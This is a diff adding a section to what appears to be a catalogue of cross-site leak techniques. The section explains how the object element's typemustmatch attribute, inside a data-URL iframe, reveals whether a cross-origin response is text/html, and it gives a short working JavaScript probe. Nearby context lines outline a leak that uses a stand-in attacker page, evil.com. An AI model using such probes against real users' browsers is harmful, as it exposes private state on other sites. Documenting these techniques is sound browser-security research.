@@ -276,3 +276,22 @@ The leak will work roughly like this:
 1. open a new window and load evil.com
 1. navigate the window to //vimctim/maybe_download
 1. after a timeout, check if the window is still same-origin
+
+
+## Object Typemustmatch
+The [Object DOM API](https://www.w3.org/TR/html50/embedded-content-0.html#the-object-element) documents that the `object` element can be loaded depended on the `Content-type` header.
+
+> The `typemustmatch` attribute is a boolean attribute whose presence indicates that the resource specified by the `data` attribute is only to be used if the value of the type attribute and the `Content-Type` of the aforementioned resource match.
+
+This functionality can be used to determine whether the response has the `Content-type: text/html`.
+
+```javascript
+let url = 'https://example.org'
+var x = document.createElement('iframe');
+x.src = `data:text/html,<object data="${url}" type=text/html typemustmatch></object>`;
+x.onload = function(){
+    if(x.contentWindow.length) console.log('text/html')
+    else console.log('not text/html')
+}
+document.head.appendChild(x);
+```
